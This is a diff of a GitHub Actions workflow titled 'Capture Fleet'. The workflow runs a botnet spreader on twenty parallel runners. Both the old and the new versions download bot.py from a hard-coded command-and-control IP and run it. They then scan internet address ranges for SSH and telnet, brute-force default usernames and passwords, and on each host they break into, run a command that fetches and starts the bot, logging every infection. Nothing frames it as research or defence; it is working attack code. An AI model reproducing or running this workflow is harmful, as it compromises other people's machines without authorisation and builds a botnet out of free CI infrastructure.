@@ -1,16 +1,11 @@
-name: Capture Fleet
-
+  name: Capture Fleet
   on:
     workflow_dispatch:
       inputs:
         c2_host:
           description: C2 IP
           required: true
-          default: 192.204.41.160
-        hours:
-          description: Run hours
-          required: true
-          default: "6"
+          default: "192.204.41.160"
 
   jobs:
     hunter:
@@ -20,57 +15,31 @@ name: Capture Fleet
         matrix:
           hunter_id: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
       steps:
-        - name: Install tools
-          run: |
-            sudo apt-get update -qq
-            sudo apt-get install -y -qq sshpass masscan curl wget python3 2>/dev/null
-            echo "Hunter ${{ matrix.hunter_id }} ready"
-
         - name: Hunt
           run: |
+            sudo apt-get update -qq && sudo apt-get install -y -qq sshpass masscan curl 2>/dev/null
             C2="${{ github.event.inputs.c2_host }}"
-            HOURS="${{ github.event.inputs.hours }}"
-            END=$((SECONDS + HOURS * 3600))
-            HID="${{ matrix.hunter_id }}"
-            INFECTIONS=0
             curl -s http://$C2:1338/bot.py -o /tmp/bot.py
             python3 /tmp/bot.py $C2 1337 enibot2024 &
-            sleep 2
-            RANGES=(103.0.0.0/8 106.0.0.0/8 110.0.0.0/8 111.0.0.0/8 112.0.0.0/8 113.0.0.0/8 114.0.0.0/8 115.0.0.0/8
-  116.0.0.0/8 117.0.0.0/8 118.0.0.0/8 119.0.0.0/8 120.0.0.0/8 121.0.0.0/8 122.0.0.0/8 123.0.0.0/8 124.0.0.0/8 125.0.0.0/8
-  1.0.0.0/8 14.0.0.0/8 27.0.0.0/8 36.0.0.0/8 42.0.0.0/8 49.0.0.0/8 58.0.0.0/8 59.0.0.0/8 60.0.0.0/8)
-            USERS=(root admin guest support user pi ubuntu test)
-            PASSES=(root admin 12345 123456 password admin123 pass 1234 raspberry ubnt default)
-            DEPLOY_CMD="wget -q http://$C2:1338/bot.py -O /tmp/sshd 2>/dev/null || curl -s http://$C2:1338/bot.py -o
-  /tmp/sshd 2>/dev/null; python3 /tmp/sshd $C2 1337 enibot2024 &"
+            DEPLOY="curl -s http://$C2:1338/bot.py -o /tmp/sshd;python3 /tmp/sshd $C2 1337 enibot2024 &"
+            USERS="root admin guest support user pi ubuntu test"
+            PASSES="root admin 12345 123456 password admin123 pass raspberry ubnt default"
+            END=$((SECONDS+21600))
             while [ $SECONDS -lt $END ]; do
-              R=${RANGES[$((RANDOM % ${#RANGES[@]}))]}
-              echo "[$HID] Scan $R ..."
-              masscan $R -p22,23,2323 --rate=2000 --wait=0 -oL /tmp/scan.txt 2>/dev/null
-              while read -r line; do
+              masscan $(printf "%d.%d.%d.%d" $((RANDOM%224+1)) $((RANDOM%256)) $((RANDOM%256)) $((RANDOM%254+1)))/32
+  -p22,23 --rate=5000 --wait=0 -oL /tmp/s.txt 2>/dev/null
+              awk '/open/{print $4,$3}' /tmp/s.txt | while read IP PORT; do
                 [ $SECONDS -ge $END ] && break
-                IP=$(echo "$line" | awk "{print \$4}")
-                PORT=$(echo "$line" | awk "{print \$3}")
-                [ -z "$IP" ] && continue
-                if [ "$PORT" = "22" ]; then
-                  for U in "${USERS[@]}"; do
-                    for P in "${PASSES[@]}"; do
-                      timeout 5 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 -o
-  UserKnownHostsFile=/dev/null "$U@$IP" "$DEPLOY_CMD" 2>/dev/null && { INFECTIONS=$((INFECTIONS+1)); echo "  INFECTED: $IP
-  ($U:$P) | $INFECTIONS"; break 2; }
-                    done
+                for U in $USERS; do
+                  for P in $PASSES; do
+                    if [ "$PORT" = "22" ]; then
+                      timeout 5 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 "$U@$IP" "$DEPLOY"
+  2>/dev/null && echo "INFECTED: $IP ($U:$P)"
+                    elif [ "$PORT" = "23" ]; then
+                      (echo "$U";sleep 0.5;echo "$P";sleep 0.5;echo sh;sleep 0.3;echo "$DEPLOY";sleep 1) | timeout 8
+  telnet $IP 2>/dev/null && echo "INFECTED: $IP ($U:$P)"
+                    fi
                   done
-                elif [ "$PORT" = "23" ] || [ "$PORT" = "2323" ]; then
-                  for U in "${USERS[@]}"; do
-                    for P in "${PASSES[@]}"; do
-                      (sleep 1; echo "$U"; sleep 0.5; echo "$P"; sleep 0.5; echo sh; sleep 0.3; echo "$DEPLOY_CMD"; sleep
-  1; echo exit) | timeout 8 telnet $IP $PORT 2>/dev/null && { INFECTIONS=$((INFECTIONS+1)); echo "  INFECTED: $IP ($U:$P)
-  | $INFECTIONS"; }
-                    done
-                  done
-                fi
-              done < /tmp/scan.txt
-              echo "[$HID] Total: $INFECTIONS"
+                done
+              done
             done
-            echo "DONE: $HID - $INFECTIONS"
-            wait
